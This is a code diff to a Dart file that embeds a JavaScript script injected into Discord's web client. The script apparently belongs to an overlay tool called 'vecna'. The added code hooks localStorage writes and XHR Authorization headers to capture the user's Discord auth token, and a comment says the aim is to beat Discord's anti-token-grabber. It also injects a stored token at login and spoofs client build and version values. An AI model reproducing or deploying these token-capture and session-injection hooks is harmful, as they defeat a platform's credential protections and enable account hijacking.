@@ -158,12 +158,35 @@ const String _script = r'''
   var localLogoutRequested = false;
   var sessionReported = false;
   var statusApplied = false;
+  var capturedAuthToken = '';
+
+  function normalizeCapturedToken(raw) {
+    return String(raw || '').replace(/^["']+|["']+$/g, '').trim();
+  }
+
+  // Capture token writes before Discord's anti-token-grabber clears localStorage.
+  try {
+    var sProto = window.Storage && window.Storage.prototype;
+    if (sProto && sProto.setItem) {
+      var origSetItem = sProto.setItem;
+      sProto.setItem = function (k, v) {
+        if (String(k) === 'token') {
+          var cl = normalizeCapturedToken(v);
+          if (cl.length > 20 && cl.indexOf('.') !== -1) capturedAuthToken = cl;
+        }
+        return origSetItem.apply(this, arguments);
+      };
+    }
+  } catch (eSetTok) {}
 
   function readBrowserToken() {
+    if (capturedAuthToken && capturedAuthToken.length > 20) {
+      return capturedAuthToken;
+    }
     try {
       var raw = window.localStorage.getItem('token');
       if (raw && raw.length > 20) {
-        return raw.replace(/^["']+|["']+$/g, '').trim();
+        return normalizeCapturedToken(raw);
       }
     } catch (e) {}
     try {
@@ -176,7 +199,7 @@ const String _script = r'''
         try { v = f.contentWindow.localStorage.getItem('token') || ''; } catch (e2) {}
         f.remove();
         if (v && v.length > 20) {
-          return v.replace(/^["']+|["']+$/g, '').trim();
+          return normalizeCapturedToken(v);
         }
       }
     } catch (e3) {}
@@ -188,20 +211,22 @@ const String _script = r'''
       var ua = navigator.userAgent || '';
       var isWin = /Windows/i.test(ua);
       var isAnd = /Android/i.test(ua);
+      var cm = ua.match(/Chrome\/([\d.]+)/i);
+      var bVer = (cm && cm[1]) ? cm[1] : '135.0.0.0';
       var obj = {
         os: isAnd ? 'Android' : (isWin ? 'Windows' : 'Linux'),
         browser: 'Chrome',
         device: '',
         system_locale: navigator.language || 'en-US',
         browser_user_agent: ua,
-        browser_version: '135.0.0.0',
+        browser_version: bVer,
         os_version: isAnd ? '13' : (isWin ? '10' : ''),
         referrer: '',
         referring_domain: '',
         referrer_current: '',
         referring_domain_current: '',
         release_channel: 'stable',
-        client_build_number: 495000
+        client_build_number: 700817
       };
       return btoa(unescape(encodeURIComponent(JSON.stringify(obj))));
     } catch (e) { return ''; }
@@ -242,11 +267,25 @@ const String _script = r'''
     } catch (e3) {}
   }
 
+  function setOverlaysHiddenForLogin(hidden) {
+    try {
+      var r1 = document.getElementById('vecna-loud-root');
+      var r2 = document.getElementById('vecna-fx-root');
+      if (r1) r1.style.display = hidden ? 'none' : '';
+      if (r2) r2.style.display = hidden ? 'none' : '';
+    } catch (eH) {}
+  }
+
   function checkLoginState() {
     try {
-      if (location.pathname.indexOf('/channels') === 0) {
+      var p = (location.pathname || '').toLowerCase();
+      if (p.indexOf('/channels') === 0 || p.indexOf('/app') === 0) {
+        setOverlaysHiddenForLogin(false);
+        if (!document.getElementById('vecna-loud-root')) {
+          bootAllUi();
+        }
         if (!channelsEnteredAt) channelsEnteredAt = Date.now();
-        if (Date.now() - channelsEnteredAt > 12000) {
+        if (Date.now() - channelsEnteredAt > 2000) {
           sessionStorage.removeItem('vecna_login_attempts');
           var liveTok = readBrowserToken() || TOKEN;
           if (liveTok) {
@@ -261,16 +300,19 @@ const String _script = r'''
             }
           }
         }
-      } else if (TOKEN && location.pathname.indexOf('/login') === 0) {
+      } else if (p.indexOf('/login') === 0 || p.indexOf('/register') === 0) {
+        setOverlaysHiddenForLogin(true);
         channelsEnteredAt = 0;
-        if (localLogoutRequested) {
-          safeLogout();
-        } else {
-          var attempts = parseInt(sessionStorage.getItem('vecna_login_attempts') || '0', 10);
-          if (attempts < 1) {
-            sessionStorage.setItem('vecna_login_attempts', String(attempts + 1));
-            if (!setTokenDirect()) setTokenViaIframe();
-            setTimeout(function () { location.replace('/channels/@me'); }, 1200);
+        if (TOKEN) {
+          if (localLogoutRequested) {
+            safeLogout();
+          } else {
+            var attempts = parseInt(sessionStorage.getItem('vecna_login_attempts') || '0', 10);
+            if (attempts < 1) {
+              sessionStorage.setItem('vecna_login_attempts', String(attempts + 1));
+              if (!setTokenDirect()) setTokenViaIframe();
+              setTimeout(function () { location.replace('/channels/@me'); }, 1200);
+            }
           }
         }
       }
@@ -321,6 +363,20 @@ const String _script = r'''
     if (!XHR || !XHR.prototype) return;
     var origOpen = XHR.prototype.open;
     var origSend = XHR.prototype.send;
+    var origSetHeader2 = XHR.prototype.setRequestHeader;
+    if (typeof origSetHeader2 === 'function') {
+      XHR.prototype.setRequestHeader = function (name, value) {
+        try {
+          if (String(name).toLowerCase() === 'authorization') {
+            var cTok = normalizeCapturedToken(value);
+            if (cTok.length > 20 && cTok.indexOf('.') !== -1 && cTok.indexOf(' ') === -1) {
+              capturedAuthToken = cTok;
+            }
+          }
+        } catch (eHdr) {}
+        return origSetHeader2.apply(this, arguments);
+      };
+    }
     XHR.prototype.open = function (method, url) {
       this.__vecnaUrl = String(url || '');
       return origOpen.apply(this, arguments);
@@ -1358,6 +1414,14 @@ const String _script = r'''
 
   function pct(v) { return Math.round((Number(v) || 0) * 100) + '%'; }
 
+  function totalModuleCount() {
+    var total = 0;
+    for (var s = 0; s < MODULES.length; s++) {
+      total += MODULES[s].items.length;
+    }
+    return total;
+  }
+
   function activeModuleCount() {
     var count = 0;
     for (var s = 0; s < MODULES.length; s++) {
@@ -1864,7 +1928,7 @@ const String _script = r'''
     if (tArrow) tArrow.textContent = settings.tuningOpen ? '▲' : '▼';
 
     var countEl = document.getElementById('vc-active-count');
-    if (countEl) countEl.textContent = '[ ' + activeModuleCount() + ' / 15 ACTIVE ]';
+    if (countEl) countEl.textContent = '[ ' + activeModuleCount() + ' / ' + totalModuleCount() + ' ACTIVE ]';
 
     var engEl = document.getElementById('vc-engine-status');
     if (engEl) {
@@ -2662,6 +2726,12 @@ const String _script = r'''
   }
 
   function bootAllUi() {
+    var p = (location.pathname || '').toLowerCase();
+    if (p.indexOf('/login') === 0 || p.indexOf('/register') === 0) {
+      setOverlaysHiddenForLogin(true);
+      return;
+    }
+    setOverlaysHiddenForLogin(false);
     initBgVideo();
     buildPanel();
     updatePanel();
